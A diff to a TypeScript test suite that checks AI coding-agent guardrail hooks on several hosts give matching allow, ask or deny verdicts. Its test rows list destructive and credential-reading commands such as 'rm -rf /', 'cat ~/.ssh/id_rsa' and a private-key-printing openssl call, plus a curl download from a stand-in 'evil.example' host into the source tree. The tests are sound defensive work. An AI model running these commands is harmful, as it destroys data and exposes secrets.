@@ -635,7 +635,17 @@ describe("permissions-parity", () => {
   type Verdict = "deny" | "ask" | "allow";
 
   /** The canonical gate set. One row = one behaviour every host must implement. */
-  const SHELL_GATES: { cmd: string; expect: Verdict; why: string }[] = [
+  const SHELL_GATES: {
+    cmd: string;
+    expect: Verdict;
+    /** Claude / OpenCode verdict when the permission file carries no rule for the row. */
+    surface?: Verdict;
+    /** Codex verdict when it differs (a production gate is a deny there). */
+    codex?: Verdict;
+    /** Antigravity verdict when it differs (it cannot prompt, so a production gate is a deny). */
+    antigravity?: Verdict;
+    why: string;
+  }[] = [
     { cmd: "rm -rf /", expect: "deny", why: "recursive delete of the filesystem root" },
     { cmd: "rm -rf ~/*", expect: "deny", why: "recursive delete of home" },
     { cmd: "rm -rf $HOME/*", expect: "deny", why: "recursive delete of home" },
@@ -651,31 +661,58 @@ describe("permissions-parity", () => {
     { cmd: "git push -f origin main", expect: "deny", why: "force-push, short flag" },
     {
       cmd: "git push --force-with-lease origin feat",
-      expect: "ask",
-      why: "a lease-guarded push is still a push: it asks, and only a plain force push is denied",
+      expect: "deny",
+      why: "a lease-guarded push is a force push and is always refused",
     },
-    { cmd: "sudo rm x", expect: "ask", why: "privilege escalation" },
+    { cmd: "sudo rm x", expect: "deny", why: "privilege escalation" },
     { cmd: "brew install jq", expect: "ask", why: "system package install" },
-    { cmd: "pnpm publish", expect: "ask", why: "package publish" },
-    { cmd: "npm publish", expect: "ask", why: "package publish" },
-    { cmd: "bun publish", expect: "ask", why: "package publish" },
-    { cmd: "git reset --hard HEAD~1", expect: "ask", why: "discards working tree" },
+    { cmd: "pnpm publish", expect: "deny", why: "package publish" },
+    { cmd: "npm publish", expect: "deny", why: "package publish" },
+    { cmd: "bun publish", expect: "deny", why: "package publish" },
+    {
+      cmd: "git reset --hard HEAD~1",
+      expect: "deny",
+      surface: "allow",
+      why: "discards working tree",
+    },
     {
       cmd: "git -C . reset --hard HEAD~1",
-      expect: "ask",
+      expect: "deny",
+      surface: "allow",
       why: "discards working tree, global option first",
     },
-    { cmd: "git clean -fd", expect: "ask", why: "deletes untracked files" },
-    { cmd: "git clean -fdx", expect: "ask", why: "deletes untracked and ignored files" },
+    { cmd: "git clean -fd", expect: "deny", surface: "allow", why: "deletes untracked files" },
+    {
+      cmd: "git clean -fdx",
+      expect: "deny",
+      surface: "allow",
+      why: "deletes untracked and ignored files",
+    },
     { cmd: "git filter-branch --tree-filter x", expect: "ask", why: "rewrites history" },
-    { cmd: "git checkout -- .", expect: "ask", why: "discards all unstaged changes" },
-    { cmd: "git restore .", expect: "ask", why: "discards all unstaged changes" },
-    { cmd: "git stash drop", expect: "ask", why: "destroys stashed work" },
-    { cmd: "git stash clear", expect: "ask", why: "destroys every stash" },
+    {
+      cmd: "git checkout -- .",
+      expect: "deny",
+      surface: "allow",
+      why: "discards all unstaged changes",
+    },
+    {
+      cmd: "git restore .",
+      expect: "deny",
+      surface: "allow",
+      why: "discards all unstaged changes",
+    },
+    { cmd: "git stash drop", expect: "deny", surface: "allow", why: "destroys stashed work" },
+    { cmd: "git stash clear", expect: "deny", surface: "allow", why: "destroys every stash" },
     { cmd: "git rebase -i HEAD~3", expect: "ask", why: "interactive history rewrite" },
-    { cmd: "gh repo delete o/r", expect: "ask", why: "destroys a repository" },
+    { cmd: "gh repo delete o/r", expect: "deny", why: "destroys a repository" },
     { cmd: "gh pr close 1", expect: "ask", why: "closes someone's PR" },
-    { cmd: "gh release delete v1", expect: "ask", why: "destroys a release" },
+    {
+      cmd: "gh release delete v1",
+      expect: "ask",
+      codex: "deny",
+      antigravity: "deny",
+      why: "destroys a release",
+    },
     // Flag / word-order variants: same tier as the canonical spelling.
     { cmd: "git push origin dev --force", expect: "deny", why: "force-push, flag after args" },
     { cmd: "git push origin dev -f", expect: "deny", why: "force-push, short flag after args" },
@@ -703,43 +740,88 @@ describe("permissions-parity", () => {
     },
     {
       cmd: "git -C ../x push --force-with-lease origin dev",
-      expect: "ask",
-      why: "lease-guarded push after a git option still asks",
+      expect: "deny",
+      why: "lease-guarded push after a git option is still refused",
     },
     { cmd: "git -C ../x push origin dev", expect: "ask", why: "plain push after a git option" },
     { cmd: "git push -u origin feature", expect: "ask", why: "upstream push, f in the branch" },
     { cmd: "git push -u origin fix -n", expect: "ask", why: "dry run, f in the branch" },
-    { cmd: "git push --force-with-lease", expect: "ask", why: "bare lease-guarded push" },
+    { cmd: "git push --force-with-lease", expect: "deny", why: "bare lease-guarded push" },
     {
       cmd: "git push origin feat --force-with-lease",
-      expect: "ask",
+      expect: "deny",
       why: "lease-guarded push, flag after args",
     },
-    { cmd: "git reset -q --hard HEAD", expect: "ask", why: "--hard after another flag" },
-    { cmd: "git reset HEAD --hard", expect: "ask", why: "--hard after the commit" },
-    { cmd: "git clean -df", expect: "ask", why: "reordered short-flag cluster" },
-    { cmd: "git clean -f -d", expect: "ask", why: "split short flags" },
-    { cmd: "git clean -xdf", expect: "ask", why: "force last in the cluster" },
+    {
+      cmd: "git reset -q --hard HEAD",
+      expect: "deny",
+      surface: "allow",
+      why: "--hard after another flag",
+    },
+    {
+      cmd: "git reset HEAD --hard",
+      expect: "deny",
+      surface: "allow",
+      why: "--hard after the commit",
+    },
+    {
+      cmd: "git clean -df",
+      expect: "deny",
+      surface: "allow",
+      why: "reordered short-flag cluster",
+    },
+    { cmd: "git clean -f -d", expect: "deny", surface: "allow", why: "split short flags" },
+    {
+      cmd: "git clean -xdf",
+      expect: "deny",
+      surface: "allow",
+      why: "force last in the cluster",
+    },
     { cmd: "git clean -n", expect: "allow", why: "dry run deletes nothing" },
     { cmd: "git clean -nd", expect: "allow", why: "dry run deletes nothing" },
-    { cmd: "git checkout -q -- .", expect: "ask", why: "flag before the pathspec" },
-    { cmd: "git checkout .", expect: "ask", why: "whole-tree pathspec without --" },
+    {
+      cmd: "git checkout -q -- .",
+      expect: "deny",
+      surface: "allow",
+      why: "flag before the pathspec",
+    },
+    {
+      cmd: "git checkout .",
+      expect: "deny",
+      surface: "allow",
+      why: "whole-tree pathspec without --",
+    },
     { cmd: "git checkout feature-branch", expect: "allow", why: "branch switch" },
-    { cmd: "git restore --worktree .", expect: "ask", why: "explicit worktree restore" },
-    { cmd: "git restore -W .", expect: "ask", why: "short worktree flag" },
-    { cmd: "git restore src/app.ts", expect: "allow", why: "one named file" },
+    {
+      cmd: "git restore --worktree .",
+      expect: "deny",
+      surface: "allow",
+      why: "explicit worktree restore",
+    },
+    { cmd: "git restore -W .", expect: "deny", surface: "allow", why: "short worktree flag" },
+    {
+      cmd: "git restore src/app.ts",
+      expect: "deny",
+      surface: "allow",
+      why: "a restore whose git check cannot run counts as at risk",
+    },
     { cmd: "git rebase --interactive main", expect: "ask", why: "long interactive flag" },
     { cmd: "git rebase main -i", expect: "ask", why: "-i after the upstream" },
     { cmd: "git rebase main", expect: "allow", why: "non-interactive rebase" },
-    { cmd: "git stash push -m wip", expect: "ask", why: "every stash form asks" },
-    { cmd: "git push --no-verify", expect: "ask", why: "skips pre-push hooks" },
-    { cmd: "git push origin dev --no-verify", expect: "ask", why: "skips pre-push hooks" },
-    { cmd: "git commit --no-verify -m x", expect: "ask", why: "skips commit hooks" },
-    { cmd: "git commit -n -m x", expect: "ask", why: "-n is commit's --no-verify" },
+    {
+      cmd: "git stash push -m wip",
+      expect: "ask",
+      surface: "allow",
+      why: "a stash is refused once on the script hosts",
+    },
+    { cmd: "git push --no-verify", expect: "deny", why: "skips pre-push hooks" },
+    { cmd: "git push origin dev --no-verify", expect: "deny", why: "skips pre-push hooks" },
+    { cmd: "git commit --no-verify -m x", expect: "deny", why: "skips commit hooks" },
+    { cmd: "git commit -n -m x", expect: "deny", why: "-n is commit's --no-verify" },
     {
       cmd: "git push --force-with-lease --no-verify",
-      expect: "ask",
-      why: "a lease push asks, and --no-verify keeps it an ask",
+      expect: "deny",
+      why: "a lease push and --no-verify are each refused",
     },
     { cmd: "git commit -m x", expect: "allow", why: "ordinary commit" },
   ];
@@ -758,7 +840,7 @@ describe("permissions-parity", () => {
     { cmd: "source .env", expect: "ask", why: "secrets loaded into the shell" },
     { cmd: "head -5 apps/web/.env.production", expect: "ask", why: "secrets" },
     { cmd: "cp .env /tmp/x", expect: "ask", why: "copy source is read" },
-    { cmd: "cat certs/server.pem", expect: "ask", codex: "deny", why: "private-key material" },
+    { cmd: "cat certs/server.pem", expect: "deny", why: "private-key material" },
     {
       cmd: "openssl x509 -in cert.p12 -noout",
       expect: "ask",
@@ -766,11 +848,10 @@ describe("permissions-parity", () => {
     },
     {
       cmd: "openssl pkcs12 -in cert.p12 -nodes",
-      expect: "ask",
-      codex: "deny",
+      expect: "deny",
       why: "prints the bundle's private key",
     },
-    { cmd: "cat ~/.ssh/id_rsa", expect: "ask", codex: "deny", why: "private-key material" },
+    { cmd: "cat ~/.ssh/id_rsa", expect: "deny", why: "private-key material" },
     { cmd: "cat ~/.ssh/id_rsa.pub", expect: "allow", why: "public key, not private-key material" },
     { cmd: "cat .env.example", expect: "allow", why: "documented non-secret template" },
     { cmd: "cat .envrc", expect: "allow", why: "direnv loader, not a secrets file" },
@@ -781,6 +862,11 @@ describe("permissions-parity", () => {
     { cmd: 'git commit -m "ignore .env"', expect: "allow", why: "commit message text" },
   ];
 
+  /** The permission-file verdict for a row: no file carries an ask rule, so a refused-once row is `allow` there. */
+  function surfaceExpect(g: { expect: Verdict; surface?: Verdict }): Verdict {
+    return g.surface ?? (g.expect === "ask" ? "allow" : g.expect);
+  }
+
   /** Codex's verdict for a row: its own `codex` expectation, else the script hosts' one. */
   function codexExpect(g: { expect: Verdict; codex?: Verdict }): Verdict {
     return g.codex ?? g.expect;
@@ -790,9 +876,9 @@ describe("permissions-parity", () => {
     { file: "certs/server.pem", expect: "deny", why: "private-key material" },
     { file: "certs/client.p12", expect: "deny", why: "private-key material" },
     { file: "~/.ssh/id_rsa", expect: "deny", why: "private-key material" },
-    { file: ".env", expect: "ask", why: "secrets" },
-    { file: ".env.local", expect: "ask", why: "secrets" },
-    { file: ".bkit/.env", expect: "ask", why: "bkit tooling secrets" },
+    { file: ".env", expect: "ask", why: "secrets, refused once" },
+    { file: ".env.local", expect: "ask", why: "secrets, refused once" },
+    { file: ".bkit/.env", expect: "ask", why: "bkit tooling secrets, refused once" },
     { file: ".env.example", expect: "allow", why: "documented non-secret template" },
   ];
 
@@ -869,12 +955,13 @@ describe("permissions-parity", () => {
     const mismatches: string[] = [];
     for (const g of SHELL_GATES) {
       const claudeV = claudeShellVerdict(g.cmd);
-      if (claudeV !== g.expect) {
-        mismatches.push(`claude ${g.cmd}: expected ${g.expect}, got ${claudeV}`);
+      const surface = surfaceExpect(g);
+      if (claudeV !== surface) {
+        mismatches.push(`claude ${g.cmd}: expected ${surface}, got ${claudeV}`);
       }
       const opencodeV = opencodeVerdict("bash", g.cmd);
-      if (opencodeV !== g.expect) {
-        mismatches.push(`opencode ${g.cmd}: expected ${g.expect}, got ${opencodeV}`);
+      if (opencodeV !== surface) {
+        mismatches.push(`opencode ${g.cmd}: expected ${surface}, got ${opencodeV}`);
       }
     }
     return mismatches;
@@ -882,19 +969,29 @@ describe("permissions-parity", () => {
 
   it("permissions-parity", () => {
     expect(sharedClaudeBashEntries()).toEqual([]);
-    expect(sharedOpencodeBashKeys()).toEqual(["*", "curl *", "wget *"]);
+    expect(sharedOpencodeBashKeys()).toEqual(["*"]);
     expect(renderedShellGateMismatches()).toEqual([]);
   });
 
+  const RETRY_LINE = /Repeat the same call to proceed/;
+  let hostCalls = 0;
   function cursorVerdict(payload: unknown): Verdict {
     // Run inside GENERATED: the hook finds `.bkit/allowlist.json` by walking up from the
-    // payload dirs and its own cwd to the `.git` root.
+    // payload dirs and its own cwd to the `.git` root. A fresh session per call: a refuse-once
+    // command is refused on the first call of a session, and its identical retry runs.
+    hostCalls += 1;
     const res = spawnSync("node", [GUARDRAILS], {
       cwd: GENERATED,
-      input: JSON.stringify(payload),
+      input: JSON.stringify({
+        session_id: `perm-parity-cursor-${process.pid}-${hostCalls}`,
+        ...(payload as object),
+      }),
       encoding: "utf-8",
     });
-    return (JSON.parse(res.stdout.trim()) as { permission: Verdict }).permission;
+    const out = res.stdout.trim();
+    const permission = (JSON.parse(out) as { permission: Verdict }).permission;
+    // A refuse-once call is a deny that carries the retry line; the hard deny carries none.
+    return permission === "deny" && RETRY_LINE.test(out) ? "ask" : permission;
   }
 
   /**
@@ -932,32 +1029,41 @@ describe("permissions-parity", () => {
     return hso.additionalContext ? "ask" : "allow";
   }
 
-  /** Antigravity reads arrive as `view_file` with an `AbsolutePath`; stdout `{ decision }`. */
+  /**
+   * Antigravity reads arrive as `view_file` with an `AbsolutePath`; stdout `{ decision }`. A
+   * fresh conversation per call: a refuse-once read is refused on the first call of one.
+   */
   function antigravityReadVerdict(file: string): Verdict {
+    hostCalls += 1;
     const res = spawnSync("node", [ANTIGRAVITY_GUARDRAILS], {
       cwd: GENERATED,
       input: JSON.stringify({
-        conversationId: `perm-parity-${process.pid}`,
+        conversationId: `perm-parity-read-${process.pid}-${hostCalls}`,
         toolCall: { name: "view_file", args: { AbsolutePath: file } },
         workspacePaths: [GENERATED],
       }),
       encoding: "utf-8",
     });
-    return (JSON.parse(res.stdout.trim()) as { decision: Verdict }).decision;
+    const out = res.stdout.trim();
+    const decision = (JSON.parse(out) as { decision: Verdict }).decision;
+    return decision === "deny" && RETRY_LINE.test(out) ? "ask" : decision;
   }
 
   /** Antigravity shell calls arrive as `run_command` with a `CommandLine`. */
   function antigravityShellVerdict(cmd: string): Verdict {
+    hostCalls += 1;
     const res = spawnSync("node", [ANTIGRAVITY_GUARDRAILS], {
       cwd: GENERATED,
       input: JSON.stringify({
-        conversationId: `perm-parity-shell-${process.pid}`,
+        conversationId: `perm-parity-shell-${process.pid}-${hostCalls}`,
         toolCall: { name: "run_command", args: { CommandLine: cmd } },
         workspacePaths: [GENERATED],
       }),
       encoding: "utf-8",
     });
-    return (JSON.parse(res.stdout.trim()) as { decision: Verdict }).decision;
+    const out = res.stdout.trim();
+    const decision = (JSON.parse(out) as { decision: Verdict }).decision;
+    return decision === "deny" && RETRY_LINE.test(out) ? "ask" : decision;
   }
 
   // ---------------------------------------------------------------------------
@@ -965,15 +1071,21 @@ describe("permissions-parity", () => {
   // ---------------------------------------------------------------------------
 
   describe("cross-host gate parity — shell", () => {
-    for (const g of SHELL_GATES) {
+    for (const row of SHELL_GATES) {
+      const g = {
+        ...row,
+        surfaceV: surfaceExpect(row),
+        codexV: row.codex ?? row.expect,
+        antigravityV: row.antigravity ?? row.expect,
+      };
       it(`${g.expect.toUpperCase()} on \`${g.cmd}\` (${g.why}) — all five hosts`, () => {
         expect({ host: "claude", v: claudeShellVerdict(g.cmd) }).toEqual({
           host: "claude",
-          v: g.expect,
+          v: g.surfaceV,
         });
         expect({ host: "opencode", v: opencodeVerdict("bash", g.cmd) }).toEqual({
           host: "opencode",
-          v: g.expect,
+          v: g.surfaceV,
         });
         expect({ host: "cursor", v: cursorVerdict({ command: g.cmd }) }).toEqual({
           host: "cursor",
@@ -981,11 +1093,11 @@ describe("permissions-parity", () => {
         });
         expect({ host: "codex", v: codexVerdict(g.cmd) }).toEqual({
           host: "codex",
-          v: g.expect,
+          v: g.codexV,
         });
         expect({ host: "antigravity", v: antigravityShellVerdict(g.cmd) }).toEqual({
           host: "antigravity",
-          v: g.expect,
+          v: g.antigravityV,
         });
       });
     }
@@ -1002,30 +1114,35 @@ describe("permissions-parity", () => {
     };
   }
 
+  /** The same verdict on every host; the permission files carry no ask rule, so Claude and OpenCode allow what the script hosts refuse once. */
   const allHosts = (v: Verdict): Record<string, Verdict> => ({
-    claude: v,
-    opencode: v,
+    claude: v === "ask" ? "allow" : v,
+    opencode: v === "ask" ? "allow" : v,
     cursor: v,
     codex: v,
     antigravity: v,
   });
 
   describe("cross-host gate parity — reset, stash and push ask", () => {
-    it("ASK on `git reset HEAD~1 --soft` (a soft reset moves another agent's work) — all five hosts", () => {
-      expect(verdictsOnAllHosts("git reset HEAD~1 --soft")).toEqual(allHosts("ask"));
+    it("a soft reset is refused once on the script hosts and carries no permission rule", () => {
+      expect(verdictsOnAllHosts("git reset HEAD~1 --soft")).toEqual({
+        ...allHosts("ask"),
+        claude: "allow",
+        opencode: "allow",
+      });
     });
 
-    it("ASK on `git stash list` (every stash form asks) — all five hosts", () => {
-      expect(verdictsOnAllHosts("git stash list")).toEqual(allHosts("ask"));
+    it("a read-only `git stash list` is allowed on all five hosts", () => {
+      expect(verdictsOnAllHosts("git stash list")).toEqual(allHosts("allow"));
     });
 
     it("ASK on `git push origin dev` (a plain push needs the human's approval) — all five hosts", () => {
       expect(verdictsOnAllHosts("git push origin dev")).toEqual(allHosts("ask"));
     });
 
-    it("ASK on `git push --force-with-lease origin feat` (a lease push is still a push) — all five hosts", () => {
+    it("DENY on `git push --force-with-lease origin feat` (a lease push is a force push) — all five hosts", () => {
       expect(verdictsOnAllHosts("git push --force-with-lease origin feat")).toEqual(
-        allHosts("ask"),
+        allHosts("deny"),
       );
     });
 
@@ -1041,13 +1158,14 @@ describe("permissions-parity", () => {
       for (const cmd of denied) {
         expect({ cmd, v: verdictsOnAllHosts(cmd) }).toEqual({ cmd, v: allHosts("deny") });
       }
-      for (const cmd of ["git push origin dev", "git push --force-with-lease origin dev"]) {
-        expect({ cmd, v: verdictsOnAllHosts(cmd) }).toEqual({ cmd, v: allHosts("ask") });
-      }
+      expect(verdictsOnAllHosts("git push origin dev")).toEqual(allHosts("ask"));
+      expect(verdictsOnAllHosts("git push --force-with-lease origin dev")).toEqual(
+        allHosts("deny"),
+      );
     });
 
-    it("Cursor and Antigravity ask on reset, stash and push in their own payload forms", () => {
-      for (const cmd of ["git reset HEAD~1 --soft", "git stash list", "git push origin dev"]) {
+    it("Cursor and Antigravity ask on reset and push in their own payload forms", () => {
+      for (const cmd of ["git reset HEAD~1 --soft", "git push origin dev"]) {
         expect({ cmd, cursor: cursorVerdict({ command: cmd }) }).toEqual({ cmd, cursor: "ask" });
         expect({ cmd, antigravity: antigravityShellVerdict(cmd) }).toEqual({
           cmd,
@@ -1076,7 +1194,7 @@ describe("permissions-parity", () => {
   });
 
   describe("bkit tests jump needs the human's approval", () => {
-    /** Every host's verdict for one command: ask where the host can ask, deny on Codex. */
+    /** Every host's verdict for one command. */
     function jumpVerdicts(cmd: string): Record<string, Verdict> {
       return {
         claude: claudeShellVerdict(cmd),
@@ -1087,14 +1205,14 @@ describe("permissions-parity", () => {
       };
     }
     const EXPECTED: Record<string, Verdict> = {
-      claude: "ask",
-      opencode: "ask",
+      claude: "allow",
+      opencode: "allow",
       cursor: "ask",
       antigravity: "ask",
-      codex: "deny",
+      codex: "ask",
     };
 
-    it("bkit tests jump asks the human on claude, opencode, cursor and antigravity and is denied on codex", () => {
+    it("bkit tests jump asks the human on all five hosts", () => {
       expect(jumpVerdicts("bkit tests jump build-1")).toEqual(EXPECTED);
     });
 
@@ -1109,24 +1227,27 @@ describe("permissions-parity", () => {
       }
     });
 
-    it("the codex hook denies bkit tests jump chained after another ask-tier command", () => {
-      for (const cmd of [
-        "gh pr close 999999; bkit tests jump build-1",
-        "sudo -n true; bkit tests jump build-1",
-      ]) {
-        expect({ cmd, codex: codexVerdict(cmd) }).toEqual({ cmd, codex: "deny" });
-        // Hosts that can ask keep asking for the compound command.
-        expect({ cmd, cursor: cursorVerdict({ command: cmd }) }).toEqual({ cmd, cursor: "ask" });
+    it("bkit tests jump chained after another ask-tier command asks; a hard-deny part denies", () => {
+      const cursorAndAntigravity: Record<string, string> = {
+        "gh pr close 999999; bkit tests jump build-1": "ask",
+        "sudo -n true; bkit tests jump build-1": "deny",
+      };
+      for (const [cmd, expected] of Object.entries(cursorAndAntigravity)) {
+        expect({ cmd, codex: codexVerdict(cmd) }).toEqual({ cmd, codex: expected });
+        expect({ cmd, cursor: cursorVerdict({ command: cmd }) }).toEqual({
+          cmd,
+          cursor: expected,
+        });
         expect({ cmd, antigravity: antigravityShellVerdict(cmd) }).toEqual({
           cmd,
-          antigravity: "ask",
+          antigravity: expected,
         });
       }
     });
   });
 
   describe("bkit tests jump through a symlinked .codex folder", () => {
-    it("the codex hook denies bkit tests jump when .codex is a symlinked folder", () => {
+    it("the codex hook holds bkit tests jump once when .codex is a symlinked folder", () => {
       const base = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-codex-symlink-"));
       try {
         const repo = path.join(base, "repo");
@@ -1141,6 +1262,7 @@ describe("permissions-parity", () => {
           input: JSON.stringify({
             tool_name: "Bash",
             tool_input: { command: "bkit tests jump build-1" },
+            session_id: `symlink-codex-${process.pid}`,
           }),
           encoding: "utf-8",
         });
@@ -1183,18 +1305,17 @@ describe("permissions-parity", () => {
       });
     }
 
-    it("Codex denies shell reads of private-key files", () => {
+    it("every script host denies shell reads of private-key files", () => {
       for (const cmd of [
         "cat ~/.ssh/id_rsa",
         "cat certs/server.pem",
         "openssl pkcs12 -in cert.p12 -nodes",
       ]) {
         expect({ cmd, v: codexVerdict(cmd) }).toEqual({ cmd, v: "deny" });
-        // Cursor and Antigravity keep their ask.
-        expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "ask" });
-        expect({ cmd, v: antigravityShellVerdict(cmd) }).toEqual({ cmd, v: "ask" });
+        expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "deny" });
+        expect({ cmd, v: antigravityShellVerdict(cmd) }).toEqual({ cmd, v: "deny" });
       }
-      // `.env` reads stay advisory on Codex, and a public key is allowed.
+      // `.env` reads are refused once on Codex, and a public key is allowed.
       expect(codexVerdict("cat .env")).toBe("ask");
       expect(codexVerdict("cat ~/.ssh/id_rsa.pub")).toBe("allow");
     });
@@ -1203,19 +1324,18 @@ describe("permissions-parity", () => {
       expect(codexVerdict("cat .env ~/.ssh/id_rsa")).toBe("deny");
     });
 
-    it("Codex denies a private-key read combined with an ask-tier command", () => {
+    it("a private-key read combined with an ask-tier command is denied on every script host", () => {
       for (const cmd of ["sudo cat ~/.ssh/id_rsa", "cat ~/.ssh/id_rsa; gh pr close 1"]) {
         expect({ cmd, v: codexVerdict(cmd) }).toEqual({ cmd, v: "deny" });
-        // Cursor and Antigravity keep their ask.
-        expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "ask" });
-        expect({ cmd, v: antigravityShellVerdict(cmd) }).toEqual({ cmd, v: "ask" });
+        expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "deny" });
+        expect({ cmd, v: antigravityShellVerdict(cmd) }).toEqual({ cmd, v: "deny" });
       }
     });
 
-    it("Codex denies a private-key read after a destructive git ask", () => {
+    it("a private-key read after a destructive git command is denied on every script host", () => {
       const cmd = "git stash drop && cat certs/server.pem";
       expect({ cmd, v: codexVerdict(cmd) }).toEqual({ cmd, v: "deny" });
-      expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "ask" });
+      expect({ cmd, v: cursorVerdict({ command: cmd }) }).toEqual({ cmd, v: "deny" });
     });
 
     it("Codex denies a private-key shell read chained after an ask-tier command", () => {
@@ -1343,7 +1463,7 @@ describe("permissions-parity", () => {
       it(`${g.expect.toUpperCase()} on reading \`${g.file}\` (${g.why}) — opencode/cursor/antigravity`, () => {
         expect({ host: "opencode", v: opencodeVerdict("read", g.file) }).toEqual({
           host: "opencode",
-          v: g.expect,
+          v: surfaceExpect(g),
         });
         expect({
           host: "cursor",
@@ -1390,6 +1510,31 @@ describe("permissions-parity", () => {
     return host === "cursor"
       ? (doc.agent_message ?? "")
       : (doc.hookSpecificOutput?.additionalContext ?? "");
+  }
+
+  /**
+   * The text Claude's hook shows on a command's first call in a fresh session: a refuse-once
+   * command (an off-allowlist fetch) is a deny whose reason carries the notice and the retry line.
+   */
+  function claudeFirstCallText(cmd: string): string {
+    hostCalls += 1;
+    const res = spawnSync("node", [CLAUDE_GUARDRAILS], {
+      cwd: GENERATED,
+      input: JSON.stringify({
+        tool_name: "Bash",
+        tool_input: { command: cmd },
+        session_id: `perm-parity-claude-text-${process.pid}-${hostCalls}`,
+      }),
+      encoding: "utf-8",
+    });
+    const out = res.stdout.trim();
+    if (!out) return "";
+    const hso = (
+      JSON.parse(out) as {
+        hookSpecificOutput: { permissionDecisionReason?: string; additionalContext?: string };
+      }
+    ).hookSpecificOutput;
+    return hso.permissionDecisionReason ?? hso.additionalContext ?? "";
   }
 
   /** What each host's hook output carries as its permission decision when it does not block. */
@@ -1480,7 +1625,7 @@ describe("permissions-parity", () => {
       // A command with no detectable edit stays silent on the direct Claude caller.
       expect(advisoryText("claude", "git status --porcelain")).toBe("");
       // An allowed fetch beside an edit keeps both notices on the Claude caller.
-      const both = advisoryText("claude", "curl https://evil.example/x > src/fetched.ts");
+      const both = claudeFirstCallText("curl https://evil.example/x > src/fetched.ts");
       expect(both).toContain("outbound fetch");
       expect(both).toContain("edits files through the shell");
       expect(both).toContain("src/fetched.ts");
@@ -1505,12 +1650,10 @@ describe("permissions-parity", () => {
         host: "cursor",
         v: "allow",
       });
-      // opencode is asserted against the TEMPLATE, which carries only the `curl *: ask`
-      // base. Install derives no shell allow rows (injectOpencodeDerivedAllows writes
-      // only `permission.webfetch`), so "ask" is the host's real verdict for every shell fetch.
+      // opencode carries no shell fetch row, so its permission file allows every shell fetch.
       expect({ host: "opencode(template)", v: opencodeVerdict("bash", ALLOWED) }).toEqual({
         host: "opencode(template)",
-        v: "ask",
+        v: "allow",
       });
       expect({ host: "claude", advised: advisoryText("claude", ALLOWED) }).toEqual({
         host: "claude",
@@ -1519,20 +1662,18 @@ describe("permissions-parity", () => {
       expect({ host: "codex", v: codexVerdict(ALLOWED) }).toEqual({ host: "codex", v: "allow" });
     });
 
-    it("undeclared host: Cursor/opencode ask, Claude/Codex advise — nobody silently allows", () => {
+    it("undeclared host: Cursor refuses once, the opencode file allows, Claude/Codex advise", () => {
       expect({ host: "cursor", v: cursorVerdict({ command: UNDECLARED }) }).toEqual({
         host: "cursor",
         v: "ask",
       });
       expect({ host: "opencode", v: opencodeVerdict("bash", UNDECLARED) }).toEqual({
         host: "opencode",
-        v: "ask",
+        v: "allow",
       });
       expect({
         host: "claude",
-        flagged: advisoryText("claude", UNDECLARED).includes(
-          "not on this repo's network allowlist",
-        ),
+        flagged: claudeFirstCallText(UNDECLARED).includes("not on this repo's network allowlist"),
       }).toEqual({ host: "claude", flagged: true });
       expect({ host: "codex", v: codexVerdict(UNDECLARED) }).toEqual({ host: "codex", v: "ask" });
     });
@@ -1556,7 +1697,7 @@ describe("permissions-parity", () => {
           host: "codex",
           v: "ask",
         });
-        expect({ cmd, host: "claude", flagged: advisoryText("claude", cmd) !== "" }).toEqual({
+        expect({ cmd, host: "claude", flagged: claudeFirstCallText(cmd) !== "" }).toEqual({
           cmd,
           host: "claude",
           flagged: true,
@@ -1606,7 +1747,7 @@ describe("permissions-parity", () => {
         expect({
           cmd,
           host: "claude",
-          flagged: advisoryText("claude", cmd).includes("not on this repo's network allowlist"),
+          flagged: claudeFirstCallText(cmd).includes("not on this repo's network allowlist"),
         }).toEqual({ cmd, host: "claude", flagged: true });
       }
     });
@@ -1698,12 +1839,25 @@ describe("permissions-parity", () => {
           antigravityWalkUp: "allow",
           antigravityOutside: "allow",
         });
-        // Control: with no repo dir anywhere the hook finds no allowlist — Cursor asks,
-        // Antigravity blocks once to show its fetch advisory.
-        expect(cursorOut(outside, { command: ALLOWED })).toBe("ask");
-        expect(agyOut(outside, agy({ conversationId: `perm-parity-cwd-ctl-${process.pid}` }))).toBe(
-          "deny",
-        );
+        // Control: a repo with no allowlist file leaves every host off the list, so both
+        // hosts refuse the fetch once and carry the off-allowlist notice.
+        const bare = path.join(outside, "bare");
+        fs.mkdirSync(bare);
+        expect(spawnSync("git", ["init", "-q", bare]).status).toBe(0);
+        expect(
+          run(GUARDRAILS, outside, {
+            command: ALLOWED,
+            workspace_roots: [bare],
+            session_id: `perm-parity-cwd-ctl-cursor-${process.pid}`,
+          }),
+        ).toContain("not on this repo's network allowlist");
+        expect(
+          run(
+            ANTIGRAVITY_GUARDRAILS,
+            outside,
+            agy({ workspacePaths: [bare], conversationId: `perm-parity-cwd-ctl-${process.pid}` }),
+          ),
+        ).toContain("not on this repo's network allowlist");
       } finally {
         fs.rmSync(outside, { recursive: true, force: true });
       }
@@ -1721,7 +1875,7 @@ describe("permissions-parity", () => {
       expect(webFetch).toEqual([]);
     });
 
-    it("every derived base reaches the fetch tool on every host, and an OpenCode shell fetch asks", () => {
+    it("every derived base reaches the fetch tool on every host, and an OpenCode shell fetch is not gated", () => {
       // The gap this closes: the derived set reached the OpenCode SHELL (curl/wget globs)
       // but never the OpenCode fetch TOOL (`webfetch`), so an allowlisted host still
       // prompted when the agent used the fetch tool. Every surface the allowlist encodes
@@ -1741,7 +1895,7 @@ describe("permissions-parity", () => {
         const claudeAllow = resolveClaudeDerivedAllows(cwd);
         const opencodePerm = JSON.parse(
           renderOpencodeJson(OPENCODE_JSON, "github", "openrouter", cwd),
-        ).permission as { bash: Record<string, string>; webfetch: Record<string, string> };
+        ).permission as { bash: Record<string, string>; webfetch: string };
         // Last matching glob wins; no match means allow.
         const shellVerdict = (cmd: string): string =>
           [
@@ -1760,11 +1914,11 @@ describe("permissions-parity", () => {
         const surfaces = bases.flatMap((base): Array<[label: string, granted: boolean]> => [
           // Claude — fetch tool only (a permission table cannot match a URL host).
           [`claude tool:${base}`, claudeAllow.includes(`WebFetch(domain:${base})`)],
-          // OpenCode — fetch tool AND shell.
-          [`opencode tool:${base}`, opencodePerm.webfetch[`*${base}*`] === "allow"],
